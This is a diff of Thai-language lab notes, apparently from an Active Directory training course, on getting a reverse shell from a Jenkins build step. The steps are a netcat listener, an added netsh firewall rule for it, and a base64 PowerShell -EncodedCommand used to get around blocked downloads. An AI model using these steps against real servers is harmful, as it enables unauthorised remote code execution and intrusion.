@@ -83,6 +83,10 @@ $encoded | clip
 C:\AD\Tools\netcat-win32-1.12\nc64.exe -lvp 443
 ```
 
+```powershell
+netsh advfirewall firewall add rule name="NC" dir=in action=allow protocol=TCP localport=443 #Allow firewall ถ้าจำเป็น
+```
+
 **ขั้นที่ 3 — ใส่ใน Jenkins Build Step**
 ```
 powershell.exe -EncodedCommand <base64ที่ copy ไว้>
@@ -90,29 +94,7 @@ powershell.exe -EncodedCommand <base64ที่ copy ไว้>
 
 **ขั้นที่ 4 — กด Build Now**
 ```
-รอ shell กลับมาที่ nc ครับ
-```
-
-
-## ทำไม EncodedCommand ถึงได้ผล
-
-```
-HFS ❌ — Firewall บล็อก
-iwr  ❌ — Firewall บล็อก
-EncodedCommand ✅ — ไม่ต้องโหลดไฟล์จากภายนอก
-                    ยัด script เข้าไปตรงๆ เลย
+รอ shell กลับมาที่ nc
 ```
 
 ---
-
-## จดไว้ครับ — Pattern นี้ใช้บ่อยมาก
-
-```
-Network บล็อก HTTP
-        ↓
-ใช้ EncodedCommand แทน
-        ↓
-ไม่ต้องพึ่ง HTTP Server เลย
-```
-
-🎯
